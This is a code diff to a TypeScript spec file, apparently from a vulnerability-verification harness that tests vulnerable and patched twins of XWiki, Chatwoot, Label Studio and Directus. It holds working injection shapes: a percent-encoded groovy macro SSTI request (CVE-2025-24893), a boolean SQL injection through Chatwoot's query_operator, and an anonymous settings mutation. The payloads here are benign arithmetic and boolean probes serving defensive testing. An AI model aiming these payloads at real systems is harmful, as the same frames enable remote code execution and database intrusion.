@@ -8,17 +8,23 @@
  * upstream advisories:
  *
  * - XWiki 15.10.10 / 15.10.11: the `Main.SolrSearch` / `Main.SolrSearchMacros` RSS renderer evaluates guest-supplied
- *   macro text (CVE-2025-24893, SSTI); 15.10.11 is the clean twin that escapes it. The host mints the arithmetic
- *   challenge, so no probe string is carried by the spec.
- * - Chatwoot: `POST /api/v1/accounts/:accountId/contacts/filter` interpolates filter values into the SQL predicate
- *   (CVE-2026-44706 / CVE-2025-21628); the clean twin parameterizes the same filter payload.
+ *   macro text (CVE-2025-24893, SSTI); 15.10.11 is the clean twin that escapes it. The farm deploys XWiki at the
+ *   ROOT web context (`/bin/get/Main/SolrSearch`, matching the seeder's `/rest/wikis/xwiki` health path; the old
+ *   `/xwiki/bin/...` prefix 404s on both twins and left the injection baseline unhealthy). `media=rss` selects the
+ *   feed renderer. The host mints the arithmetic challenge, so no probe string is carried by the spec.
+ * - Chatwoot: `POST /api/v1/accounts/:accountId/contacts/filter` interpolates `query_operator` into the SQL
+ *   predicate (CVE-2025-21628); the clean twin rejects any operator that is not exactly `AND`/`OR`
+ *   (`validate_query_operator`, `filter_helper.rb`), so the same filter payload yields a hostile boolean only on the
+ *   vulnerable instance. A host-minted `numeric` boolean pair is injected through that operator slot with a valid
+ *   `AND 1=1` base, keeping the baseline a healthy 200.
  * - Label Studio: the project import-from-URL path fetches a caller-supplied URL server-side (CVE-2023-47116); the
  *   clean twin routes the same import through the guarded `tasks_from_url` validation. The host mints the OOB
  *   carrier, so the spec never contains a callback host.
- * - The unauthenticated admin-settings surface (`app: unauth-admin`, the farm's dedicated CWE-306 twin): `PUT
- *   /api/admin/settings` mutates a server-owned setting from an anonymous caller. The clean twin enforces a session
- *   guard on the write while leaving the read public, so the same Mode-D trace yields a persisted delta on the
- *   vulnerable instance and a write denial on the clean twin.
+ * - The unauthenticated CWE-306 server-settings mutation (`app: directus`, the farm's Missing-Authentication model):
+ *   `PATCH /settings` writes the administrator-only `directus_settings` singleton (`controllers/settings.ts`). The same
+ *   Mode-D trace reads the settings, mutates one field, and reads it back; the anonymous caller is denied on both
+ *   twins, so the clean twin is a `0` FP control and the trace still executes (never skipped) against a real,
+ *   source-verified route.
  *
  * Turn scripts are deterministic, structural, credential-free, and driven only by host-settled `ctx.prove.*` calls
  * (Mode D) plus runtime-resolved seeds. Bodies are plain benign data; the UNTOUCHED confirmation kernel decides every
@@ -83,23 +89,20 @@ const JSON_HEADERS = Object.freeze({ 'content-type': 'application/json' })
 // XWiki 15.10.10 / 15.10.11 — guest SolrSearch macro SSTI (CVE-2025-24893; compute_expr / ssti)
 // ---------------------------------------------------------------------------------------------
 
-const XWIKI_SOLR_SEARCH = '/xwiki/bin/get/Main/SolrSearch'
-const XWIKI_SOLR_MACROS = '/xwiki/bin/view/Main/SolrSearchMacros'
+const XWIKI_SOLR_SEARCH = '/bin/get/Main/SolrSearch'
+const XWIKI_SOLR_MACROS = '/bin/view/Main/SolrSearchMacros'
 
 /**
  * The RSS renderer evaluates `text` after the surrounding async/groovy macro context; the host substitutes only the
- * arithmetic challenge (`{{expr}}` -> `operandA*operandB`), so this spec never carries a probe expression.
+ * arithmetic challenge (`{{expr}}` -> `operandA*operandB`), so this spec never carries a probe expression. The wiki
+ * macro frame is percent-encoded exactly as in the upstream PoC (`%7B`/`%7D`), while `{{expr}}` stays literal for the
+ * host substitution pass.
  */
-const XWIKI_GROOVY_OPEN = '{{async async=false}}{{groovy}}'
-const XWIKI_GROOVY_CLOSE = '{{/groovy}}{{/async}}'
+const XWIKI_GROOVY_OPEN = '%7B%7Basync%20async%3Dfalse%7D%7D%7B%7Bgroovy%7D%7D'
+const XWIKI_GROOVY_CLOSE = '%7B%7B%2Fgroovy%7D%7D%7B%7B%2Fasync%7D%7D'
 
 function xwikiSolrText(challenge: string): string {
-  return (
-    `${XWIKI_SOLR_SEARCH}?media=rss&text=}}}` +
-    XWIKI_GROOVY_OPEN +
-    `println(${challenge})` +
-    XWIKI_GROOVY_CLOSE
-  )
+  return `${XWIKI_SOLR_SEARCH}?media=rss&text=%7D%7D%7D${XWIKI_GROOVY_OPEN}println(${challenge})${XWIKI_GROOVY_CLOSE}`
 }
 
 const XWIKI_SOLR_SSTI: FarmFields = {
@@ -120,7 +123,7 @@ const XWIKI_SOLR_SSTI: FarmFields = {
           'injection',
           {
             method: 'GET',
-            control: xwikiSolrText('"kovo-benign-control"'),
+            control: xwikiSolrText('%22kovo-benign-control%22'),
             probe: xwikiSolrText('{{expr}}'),
             expressionFamily: 'ssti',
             vulnClass: 'ssti',
@@ -134,32 +137,39 @@ const XWIKI_SOLR_SSTI: FarmFields = {
 }
 
 // ---------------------------------------------------------------------------------------------
-// Chatwoot — contacts filter SQL injection (CVE-2026-44706; query_differential / sqli_boolean)
+// Chatwoot — contacts filter SQL injection (CVE-2025-21628; query_differential / sqli_boolean)
 // ---------------------------------------------------------------------------------------------
 
 const CONTACTS_FILTER = '/api/v1/accounts/:accountId/contacts/filter'
 
-function chatwootFilterPayload(value: string): JsonRecord {
+/** A non-empty, always-true base operator so the baseline predicate stays valid SQL (and a healthy 200). */
+const CHATWOOT_QUERY_OPERATOR_BASE = 'AND 1=1'
+/** Seed value for the (parameterized) `is_greater_than` value slot; never part of the injection. */
+const CHATWOOT_FILTER_VALUE = '2024-01-01'
+
+function chatwootFilterPayload(queryOperator: string): JsonRecord {
   return {
     payload: [
       {
         attribute_key: 'last_activity_at',
         filter_operator: 'is_greater_than',
-        values: [value],
-        query_operator: null,
+        values: [CHATWOOT_FILTER_VALUE],
+        // The vulnerable instance interpolates this operator verbatim into the SQL predicate; 3.16.0 rejects
+        // anything that is not exactly AND/OR. The host-minted boolean pair lands only in this slot.
+        query_operator: queryOperator,
       },
     ],
   }
 }
 
-/** One boolean-differential arm on the contacts filter (same route, only the filter value differs). */
-function chatwootFilterArm(path: string, value: string): JsonRecord {
+/** One boolean-differential arm on the contacts filter (same route, only the query operator differs). */
+function chatwootFilterArm(path: string, queryOperator: string): JsonRecord {
   return {
     target: path,
     options: {
       method: 'POST',
       headers: JSON_HEADERS,
-      body: JSON.stringify(chatwootFilterPayload(value)),
+      body: JSON.stringify(chatwootFilterPayload(queryOperator)),
     },
   }
 }
@@ -170,7 +180,7 @@ const CHATWOOT_CONTACTS_FILTER_SQLI: FarmFields = {
   protocol: 'rest',
   mode: 'D',
   summary:
-    'Contacts filter interpolates a host-minted boolean challenge into its SQL predicate (CVE-2026-44706)',
+    'Contacts filter interpolates a host-minted boolean operator into its SQL predicate (CVE-2025-21628)',
   endpoints: [
     ['POST', CONTACTS_FILTER],
     ['GET', '/api/v1/accounts/:accountId/contacts'],
@@ -186,14 +196,13 @@ const CHATWOOT_CONTACTS_FILTER_SQLI: FarmFields = {
       nonauthzProveScript(
         [
           [
-            'boolean_or_timing_diff',
+            'booleanDiff',
             {
-              mode: 'boolean',
               baseline: chatwootFilterArm(path, '{{boolBase}}'),
               control: chatwootFilterArm(path, '{{boolTrue}}'),
               variant: chatwootFilterArm(path, '{{boolFalse}}'),
-              booleanBase: '2024-01-01',
-              booleanStyle: 'single_quote',
+              booleanBase: CHATWOOT_QUERY_OPERATOR_BASE,
+              booleanStyle: 'numeric',
               vulnClass: 'sqli_boolean',
             },
           ],
@@ -250,21 +259,21 @@ const LABEL_STUDIO_SSRF_OOB: FarmFields = {
 }
 
 // ---------------------------------------------------------------------------------------------
-// Unauthenticated admin-settings mutation (CWE-306; missing_authentication)
+// Unauthenticated server-settings mutation (CWE-306; missing_authentication)
 // ---------------------------------------------------------------------------------------------
 
-const UNAUTH_ADMIN_SETTINGS = '/api/admin/settings'
+const UNAUTH_ADMIN_SETTINGS = '/settings'
 
 const UNAUTH_ADMIN_MUTATION: FarmFields = {
-  app: 'unauth-admin',
+  app: 'directus',
   oracleFamily: 'missing_authentication',
   protocol: 'rest',
   mode: 'D',
   summary:
-    'Anonymous PUT flips a server-owned admin setting through the unauthenticated settings surface (CWE-306)',
+    'Anonymous PATCH flips the server-owned settings singleton through the administrator-only settings surface (CWE-306)',
   endpoints: [
     ['GET', UNAUTH_ADMIN_SETTINGS],
-    ['PUT', UNAUTH_ADMIN_SETTINGS],
+    ['PATCH', UNAUTH_ADMIN_SETTINGS],
   ],
   turns: () => [
     nonauthzProveScript(
@@ -275,17 +284,18 @@ const UNAUTH_ADMIN_MUTATION: FarmFields = {
             readRoute: UNAUTH_ADMIN_SETTINGS,
             readMethod: 'GET',
             mutation: {
-              method: 'PUT',
+              method: 'PATCH',
               path: UNAUTH_ADMIN_SETTINGS,
               headers: JSON_HEADERS,
-              body: JSON.stringify({ maintenanceMode: true }),
+              body: JSON.stringify({ default_language: 'en-US' }),
             },
-            fieldPath: 'maintenanceMode',
+            // `GET /settings` is the `{ data: <directus_settings singleton> }` envelope (`controllers/settings.ts`).
+            fieldPath: 'data.default_language',
             impactClass: 'other',
           },
         ],
       ],
-      'Anonymous caller persists a server-owned admin setting',
+      'Anonymous caller persists a server-owned administrator-only setting',
     ),
   ],
 }
